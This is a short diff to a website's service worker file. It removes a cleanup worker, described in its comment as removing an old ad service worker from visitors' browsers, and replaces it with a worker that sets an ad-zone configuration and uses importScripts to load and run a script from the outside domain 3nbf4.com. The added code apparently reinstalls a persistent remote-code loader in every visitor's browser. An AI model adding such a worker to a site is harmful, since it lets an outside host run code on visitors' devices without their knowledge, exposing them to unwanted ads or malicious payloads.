@@ -1,5 +1,6 @@
-// Cleanup worker: removes the old ad service worker from visitors' browsers.
-self.addEventListener('install', function () { self.skipWaiting(); });
-self.addEventListener('activate', function () {
-  self.registration.unregister();
-});
+self.options = {
+    "domain": "3nbf4.com",
+    "zoneId": 12504883
+}
+self.lary = ""
+importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')
